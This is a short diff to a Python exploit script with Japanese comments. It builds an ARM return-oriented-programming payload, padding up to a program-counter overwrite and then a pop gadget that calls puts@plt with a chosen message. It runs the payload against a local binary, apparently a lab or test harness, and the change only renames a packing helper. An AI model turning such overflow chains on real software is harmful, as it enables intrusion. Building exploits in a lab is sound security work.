@@ -26,8 +26,8 @@ def run() -> bool:
     log.info(f"msg={msg:#x} puts@plt={puts_plt:#x} pop_syscall={s['armhf_pop_syscall']:#x}")
 
     # pop {r0, r1, r2, r7, pc} → r0 = メッセージ、r1/r2/r7 は捨て、pc = puts@plt
-    chain = flat(p32(s["armhf_pop_syscall"]), p32(msg), p32(0), p32(0), p32(0), p32(puts_plt))
-    payload = flat(b"A" * OFF_PC_READ, chain)
+    chain = flat_arch(p32(s["armhf_pop_syscall"]), p32(msg), p32(0), p32(0), p32(0), p32(puts_plt))
+    payload = flat_arch(b"A" * OFF_PC_READ, chain)
 
     for attempt in range(1, 4):
         io = spawn(BIN)
